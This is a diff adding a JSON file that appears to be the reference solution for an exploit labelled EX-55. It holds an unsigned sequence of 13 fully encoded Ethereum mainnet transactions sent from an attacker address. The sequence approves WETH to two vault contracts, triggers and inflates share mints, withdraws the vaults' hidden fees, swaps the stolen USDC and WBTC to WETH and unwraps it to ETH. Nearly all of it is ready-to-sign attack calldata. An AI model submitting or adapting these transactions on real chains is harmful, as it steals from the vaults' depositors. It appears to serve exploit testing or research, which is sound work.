@@ -1,0 +1,126 @@
+{
+  "chain_id": 1,
+  "pinned_block": 26682521,
+  "note": "Unsigned reference transaction sequence for EX-55 (all-WETH path, 0.33 WETH principal, EOA-only tx.origin==msg.sender). Nonces are attacker_account_nonce + step-1. Approvals are one-time max; deposit/withdraw calldata reflects pinned state at block 26682521. The Foundry script recomputes shares/balances dynamically. Do not sign with a key you do not control; no key material is stored here.",
+  "transactions": [
+    {
+      "step": 1,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2",
+      "value": "0",
+      "data": "0x095ea7b3000000000000000000000000dba8d7fd59a1406a5f101680230802b131c56aedffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "gas_hint": 46000,
+      "purpose": "WETH.approve(V1,max)"
+    },
+    {
+      "step": 2,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2",
+      "value": "0",
+      "data": "0x095ea7b300000000000000000000000049ba6f7e2c6eeeb6b8afebfa9333d23223592af8ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "gas_hint": 46000,
+      "purpose": "WETH.approve(V2,max)"
+    },
+    {
+      "step": 3,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xDba8d7Fd59a1406A5F101680230802B131c56aED",
+      "value": "0",
+      "data": "0x00aeef8a000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000f42400000000000000000000000000000000000000000000000000000000000000000",
+      "gas_hint": 247200,
+      "purpose": "V1.deposit(0,1e6,0) trigger touches UniV3 position"
+    },
+    {
+      "step": 4,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xDba8d7Fd59a1406A5F101680230802B131c56aED",
+      "value": "0",
+      "data": "0x00aeef8a00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000494654067e100000000000000000000000000000000000000000000000000000000000000000000",
+      "gas_hint": 203900,
+      "purpose": "V1.deposit(0,0.33e18,0) mints inflated shares"
+    },
+    {
+      "step": 5,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xDba8d7Fd59a1406A5F101680230802B131c56aED",
+      "value": "0",
+      "data": "0x2e1a7d4d000000000000000000000000000000000000000000000000022be48455c02cf4",
+      "gas_hint": 228450,
+      "purpose": "V1.withdraw(156469869099887860) collects hidden fees"
+    },
+    {
+      "step": 6,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0x49bA6F7E2C6eeEB6b8aFeBFa9333d23223592Af8",
+      "value": "0",
+      "data": "0x00aeef8a000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000f42400000000000000000000000000000000000000000000000000000000000000000",
+      "gas_hint": 282900,
+      "purpose": "V2.deposit(0,1e6,0) trigger"
+    },
+    {
+      "step": 7,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0x49bA6F7E2C6eeEB6b8aFeBFa9333d23223592Af8",
+      "value": "0",
+      "data": "0x00aeef8a00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000494654067e100000000000000000000000000000000000000000000000000000000000000000000",
+      "gas_hint": 101850,
+      "purpose": "V2.deposit(0,0.33e18,0) mints inflated shares"
+    },
+    {
+      "step": 8,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0x49bA6F7E2C6eeEB6b8aFeBFa9333d23223592Af8",
+      "value": "0",
+      "data": "0x2e1a7d4d0000000000000000000000000000000000000000000000000476c04eb0c69f67",
+      "gas_hint": 241000,
+      "purpose": "V2.withdraw(321655867609358183) collects hidden WBTC/WETH fees"
+    },
+    {
+      "step": 9,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48",
+      "value": "0",
+      "data": "0x095ea7b300000000000000000000000068b3465833fb72a70ecdf485e0e4c7bd8665fc45ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "gas_hint": 46000,
+      "purpose": "USDC.approve(SwapRouter02,max)"
+    },
+    {
+      "step": 10,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0x2260FAC5E5542a773Aa44fBCfeDf7C193bc2C599",
+      "value": "0",
+      "data": "0x095ea7b300000000000000000000000068b3465833fb72a70ecdf485e0e4c7bd8665fc45ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "gas_hint": 46000,
+      "purpose": "WBTC.approve(SwapRouter02,max)"
+    },
+    {
+      "step": 11,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0x68b3465833fb72A70ecDF485E0e4C7bD8665Fc45",
+      "value": "0",
+      "data": "0x04e45aaf000000000000000000000000a0b86991c6218b36c1d19d4a2e9eb0ce3606eb48000000000000000000000000c02aaa39b223fe8d0a0e5c4f27ead9083c756cc200000000000000000000000000000000000000000000000000000000000001f4000000000000000000000000000000000000000000000000000000000000beef000000000000000000000000000000000000000000000000000000000b4939dc00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+      "gas_hint": 120000,
+      "purpose": "SwapRouter02.exactInputSingle 189.348316 USDC -> WETH (0.05% pool, recipient <ATTACKER_ADDRESS>)"
+    },
+    {
+      "step": 12,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0x68b3465833fb72A70ecDF485E0e4C7bD8665Fc45",
+      "value": "0",
+      "data": "0x04e45aaf0000000000000000000000002260fac5e5542a773aa44fbcfedf7c193bc2c599000000000000000000000000c02aaa39b223fe8d0a0e5c4f27ead9083c756cc200000000000000000000000000000000000000000000000000000000000001f4000000000000000000000000000000000000000000000000000000000000beef00000000000000000000000000000000000000000000000000000000000229fb00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+      "gas_hint": 90000,
+      "purpose": "SwapRouter02.exactInputSingle 141819 WBTC sat -> WETH (0.05% pool, recipient <ATTACKER_ADDRESS>)"
+    },
+    {
+      "step": 13,
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2",
+      "value": "0",
+      "data": "0x2e1a7d4d00000000000000000000000000000000000000000000000007e06fc821e14aa2",
+      "gas_hint": 50000,
+      "purpose": "WETH.withdraw(567576458401237666) -> native ETH to attacker (amount at pinned state; script computes live balance)"
+    }
+  ],
+  "total_gas_estimate": 1934745,
+  "base_fee_per_gas_wei_pin": "80372436"
+}
